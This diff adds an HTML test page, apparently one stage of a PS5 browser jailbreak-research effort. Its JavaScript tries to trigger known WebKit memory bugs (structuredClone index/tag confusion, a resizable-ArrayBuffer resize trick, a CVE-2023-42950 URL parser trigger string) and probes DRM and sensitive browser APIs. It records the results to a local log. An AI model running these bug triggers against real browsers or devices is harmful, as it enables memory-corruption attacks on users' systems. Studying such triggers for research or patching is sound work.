@@ -1,0 +1,339 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>Stage 19: structuredClone Confusion</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:20px;font-size:14px">
+<h2>Stage 19: structuredClone Index/Tag Confusion + EME Probe</h2>
+<pre id="log"></pre>
+<script>
+const L = document.getElementById('log');
+function log(m) {
+  L.textContent += m + '\n';
+  try { const x = new XMLHttpRequest(); x.open('POST', '/log', false); x.send('[PS5] ' + m); } catch(e) {}
+}
+
+const NonIndexPropertiesTag = 0xFFFFFFFD;
+const TerminatorTag = 0xFFFFFFFF;
+
+log('=== Stage 19: structuredClone confusion ===');
+
+// --- Test SA: Array index = NonIndexPropertiesTag (bug 262616) ---
+log('--- SA: Array index 0xFFFFFFFD (NonIndexPropertiesTag) ---');
+try {
+  const a = [];
+  a[0] = 'first';
+  a[1] = 'second';
+  a[NonIndexPropertiesTag] = 'CONFUSED';
+  a.myProp = 'named_prop';
+
+  log('SA: source array[0]=' + a[0]);
+  log('SA: source array[0xFFFFFFFD]=' + a[NonIndexPropertiesTag]);
+  log('SA: source array.myProp=' + a.myProp);
+  log('SA: source array.length=' + a.length);
+
+  const cloned = structuredClone(a);
+  log('SA: cloned.length=' + cloned.length);
+  log('SA: cloned[0]=' + cloned[0]);
+  log('SA: cloned[1]=' + cloned[1]);
+  log('SA: cloned[0xFFFFFFFD]=' + cloned[NonIndexPropertiesTag]);
+  log('SA: cloned.myProp=' + cloned.myProp);
+
+  // Check type confusion: did NonIndexPropertiesTag cause wrong parsing?
+  const keys = Object.keys(cloned);
+  log('SA: cloned keys count=' + keys.length);
+  log('SA: cloned keys=' + keys.join(','));
+
+  // Check if extra properties appeared
+  for (const k of keys) {
+    if (k !== '0' && k !== '1' && k !== String(NonIndexPropertiesTag) && k !== 'myProp') {
+      log('SA: *** UNEXPECTED KEY: ' + k + ' = ' + String(cloned[k]).substring(0, 50));
+    }
+  }
+
+  if (cloned[NonIndexPropertiesTag] === 'CONFUSED' && cloned.myProp === 'named_prop') {
+    log('SA: NORMAL (no confusion)');
+  } else {
+    log('SA: *** CONFUSION DETECTED! cloned[0xFFFFFFFD]=' + cloned[NonIndexPropertiesTag] + ' myProp=' + cloned.myProp);
+  }
+} catch(e) {
+  log('SA: ERROR ' + e);
+}
+
+// --- Test SB: Minimal index confusion (only 0xFFFFFFFD element) ---
+log('--- SB: Minimal NonIndexPropertiesTag confusion ---');
+try {
+  const b = [];
+  b[NonIndexPropertiesTag] = 42;
+
+  const cloned = structuredClone(b);
+  log('SB: source[0xFFFFFFFD]=' + b[NonIndexPropertiesTag]);
+  log('SB: cloned.length=' + cloned.length);
+  log('SB: cloned[0xFFFFFFFD]=' + cloned[NonIndexPropertiesTag]);
+
+  const keys = Object.keys(cloned);
+  log('SB: keys=' + keys.join(','));
+
+  if (cloned[NonIndexPropertiesTag] !== 42) {
+    log('SB: *** VALUE CHANGED! Expected 42, got ' + cloned[NonIndexPropertiesTag]);
+  }
+} catch(e) {
+  log('SB: ERROR ' + e);
+}
+
+// --- Test SC: Index 0xFFFFFFFE (TerminatorTag-1) + 0xFFFFFFFD ---
+log('--- SC: Multiple high indices ---');
+try {
+  const c = [];
+  c[0] = 'zero';
+  c[NonIndexPropertiesTag] = 'TAG_FD';
+  c[0xFFFFFFFE] = 'TAG_FE';
+  c.extra = 'extra_prop';
+
+  log('SC: source has keys: ' + Object.keys(c).join(','));
+
+  const cloned = structuredClone(c);
+  log('SC: cloned.length=' + cloned.length);
+  log('SC: cloned[0]=' + cloned[0]);
+  log('SC: cloned[0xFFFFFFFD]=' + cloned[NonIndexPropertiesTag]);
+  log('SC: cloned[0xFFFFFFFE]=' + cloned[0xFFFFFFFE]);
+  log('SC: cloned.extra=' + cloned.extra);
+
+  const clonedKeys = Object.keys(cloned);
+  log('SC: cloned keys=' + clonedKeys.join(','));
+} catch(e) {
+  log('SC: ERROR ' + e);
+}
+
+// --- Test SD: Named prop value crafted to look like serialized data ---
+log('--- SD: Crafted value after confusion index ---');
+try {
+  const d = [];
+  d[0] = 'anchor';
+  // If the deserializer skips to objectStartVisitMember after seeing 0xFFFFFFFD,
+  // the value '42' will be interpreted as a property name string length or tag
+  d[NonIndexPropertiesTag] = new Float64Array([1.1, 2.2, 3.3, 4.4]).buffer;
+  d.prop1 = 'value1';
+  d.prop2 = new ArrayBuffer(16);
+
+  const cloned = structuredClone(d);
+  log('SD: cloned[0]=' + cloned[0]);
+  log('SD: cloned[0xFFFFFFFD] type=' + typeof cloned[NonIndexPropertiesTag]);
+  if (cloned[NonIndexPropertiesTag] instanceof ArrayBuffer) {
+    log('SD: AB size=' + cloned[NonIndexPropertiesTag].byteLength);
+    const v = new Float64Array(cloned[NonIndexPropertiesTag]);
+    log('SD: AB data=' + Array.from(v).join(','));
+  }
+  log('SD: cloned.prop1=' + cloned.prop1);
+  log('SD: cloned.prop2 type=' + typeof cloned.prop2);
+
+  // Check for ANY unexpected keys
+  for (const k of Object.keys(cloned)) {
+    if (!['0', String(NonIndexPropertiesTag), 'prop1', 'prop2'].includes(k)) {
+      log('SD: *** UNEXPECTED KEY: ' + k);
+    }
+  }
+} catch(e) {
+  log('SD: ERROR ' + e);
+}
+
+// --- Test SE: postMessage index confusion ---
+log('--- SE: postMessage with index confusion ---');
+try {
+  const ch = new MessageChannel();
+  const e = [];
+  e[NonIndexPropertiesTag] = 'confused_via_postMessage';
+  e.named = 'named_via_postMessage';
+
+  ch.port2.onmessage = function(ev) {
+    const data = ev.data;
+    log('SE: received type=' + typeof data);
+    log('SE: data[0xFFFFFFFD]=' + data[NonIndexPropertiesTag]);
+    log('SE: data.named=' + data.named);
+    log('SE: keys=' + Object.keys(data).join(','));
+
+    if (data[NonIndexPropertiesTag] !== 'confused_via_postMessage') {
+      log('SE: *** POSTMESSAGE CONFUSION! value=' + data[NonIndexPropertiesTag]);
+    }
+  };
+
+  ch.port1.postMessage(e);
+  log('SE: sent via MessageChannel');
+} catch(e) {
+  log('SE: ERROR ' + e);
+}
+
+// --- Test SF: BroadcastChannel confusion ---
+log('--- SF: BroadcastChannel with index confusion ---');
+try {
+  const bc1 = new BroadcastChannel('sc_test');
+  const bc2 = new BroadcastChannel('sc_test');
+
+  const f = [];
+  f[NonIndexPropertiesTag] = {leaked: true, data: new ArrayBuffer(8)};
+  f.name = 'broadcast_test';
+
+  bc2.onmessage = function(ev) {
+    const data = ev.data;
+    log('SF: received type=' + typeof data);
+    log('SF: data[0xFFFFFFFD]=' + JSON.stringify(data[NonIndexPropertiesTag]));
+    log('SF: data.name=' + data.name);
+    log('SF: keys=' + Object.keys(data).join(','));
+    bc1.close();
+    bc2.close();
+  };
+
+  bc1.postMessage(f);
+  log('SF: sent via BroadcastChannel');
+} catch(e) {
+  log('SF: ERROR ' + e);
+}
+
+// --- Test SG: RAB + structuredClone ArrayBufferView fail (bug 263794) ---
+log('--- SG: RAB resize during structuredClone ---');
+try {
+  const rab = new ArrayBuffer(0, {maxByteLength: 1});
+  const arr = [rab];
+
+  arr.__defineGetter__(1, () => {
+    rab.resize(1);
+    return new DataView(rab, 1);
+  });
+
+  arr[0x25] = (new Uint8Array([1, 2, 3, 4, 1, 1, 1, 1, 1, 1, 1, 1, 2, 2, 2, 2, 2, 2, 2, 2,
+    0x01, 0x00, 0x00, 0x00, 0x03, 0xff, 0xff, 0xff, 0xff])).buffer;
+
+  const result = structuredClone(arr);
+  log('SG: clone succeeded, result type=' + typeof result);
+  log('SG: result length=' + result.length);
+  for (let i = 0; i < Math.min(result.length, 5); i++) {
+    log('SG: result[' + i + ']=' + result[i] + ' type=' + typeof result[i]);
+  }
+} catch(e) {
+  log('SG: ' + e);
+}
+
+// --- Test SH: EME (requestMediaKeySystemAccess) availability ---
+log('--- SH: EME / requestMediaKeySystemAccess ---');
+try {
+  log('SH: navigator.requestMediaKeySystemAccess=' + typeof navigator.requestMediaKeySystemAccess);
+
+  if (typeof navigator.requestMediaKeySystemAccess === 'function') {
+    log('SH: *** EME IS AVAILABLE! Testing key systems...');
+
+    const keySystems = [
+      'com.widevine.alpha',
+      'com.apple.fps',
+      'com.apple.fps.1_0',
+      'com.apple.fps.3_0',
+      'org.w3.clearkey',
+      'com.microsoft.playready',
+      'com.sony.drm'
+    ];
+
+    for (const ks of keySystems) {
+      try {
+        const p = navigator.requestMediaKeySystemAccess(ks, [{
+          initDataTypes: ['cenc'],
+          videoCapabilities: [{contentType: 'video/mp4; codecs="avc1.42E01E"'}]
+        }]);
+        p.then(access => {
+          log('SH: ' + ks + ' = SUPPORTED! access=' + access);
+        }).catch(err => {
+          log('SH: ' + ks + ' = rejected: ' + err.message);
+        });
+      } catch(e) {
+        log('SH: ' + ks + ' sync error: ' + e);
+      }
+    }
+  } else {
+    log('SH: EME NOT available');
+  }
+} catch(e) {
+  log('SH: ERROR ' + e);
+}
+
+// --- Test SI: URLParser stale pointer (CVE-2023-42950) ---
+log('--- SI: URLParser stale pointer probe ---');
+try {
+  const triggerChars = String.fromCharCode(117, 67, 45, 112, 50, 57, 122, 86, 51, 72, 81, 67, 110, 100, 111, 43, 58, 74);
+  log('SI: trigger string=' + triggerChars);
+
+  // Try setting video poster (from the WebKit test case)
+  const v = document.createElement('video');
+  v.id = 'urltest';
+  document.body.appendChild(v);
+
+  try {
+    v.poster = triggerChars;
+    log('SI: video.poster set OK, poster=' + v.poster);
+  } catch(e) {
+    log('SI: video.poster error: ' + e);
+  }
+
+  // Try as link href
+  try {
+    const link = document.createElement('a');
+    link.href = triggerChars;
+    log('SI: link.href=' + link.href);
+  } catch(e) {
+    log('SI: link error: ' + e);
+  }
+
+  // Try as image src
+  try {
+    const img = document.createElement('img');
+    img.src = triggerChars;
+    log('SI: img.src=' + img.src);
+  } catch(e) {
+    log('SI: img error: ' + e);
+  }
+
+  document.body.removeChild(v);
+  log('SI: no crash = likely patched or not triggerable this way');
+} catch(e) {
+  log('SI: ERROR ' + e);
+}
+
+// --- Test SJ: Enumerate all accessible API surfaces ---
+log('--- SJ: Security-relevant API check ---');
+try {
+  const checks = {
+    'MediaKeys': typeof window.MediaKeys,
+    'MediaKeySession': typeof window.MediaKeySession,
+    'MediaKeySystemAccess': typeof window.MediaKeySystemAccess,
+    'MediaKeyStatusMap': typeof window.MediaKeyStatusMap,
+    'MediaEncryptedEvent': typeof window.MediaEncryptedEvent,
+    'RTCPeerConnection': typeof window.RTCPeerConnection,
+    'SpeechRecognition': typeof window.SpeechRecognition,
+    'webkitSpeechRecognition': typeof window.webkitSpeechRecognition,
+    'PaymentRequest': typeof window.PaymentRequest,
+    'Notification': typeof window.Notification,
+    'PushManager': typeof window.PushManager,
+    'Serial': typeof navigator.serial,
+    'USB': typeof navigator.usb,
+    'Bluetooth': typeof navigator.bluetooth,
+    'Clipboard': typeof navigator.clipboard,
+    'Credentials': typeof navigator.credentials,
+    'Geolocation': typeof navigator.geolocation,
+    'Permissions': typeof navigator.permissions,
+    'Locks': typeof navigator.locks,
+    'StorageManager': typeof navigator.storage,
+    'CacheStorage': typeof window.CacheStorage,
+    'BackgroundFetchManager': typeof window.BackgroundFetchManager
+  };
+
+  for (const [name, val] of Object.entries(checks)) {
+    if (val !== 'undefined') {
+      log('SJ: ' + name + ' = ' + val);
+    }
+  }
+} catch(e) {
+  log('SJ: ERROR ' + e);
+}
+
+// Give async tests time
+setTimeout(() => {
+  log('=== Stage 19 complete ===');
+}, 3000);
+</script>
+</body>
+</html>
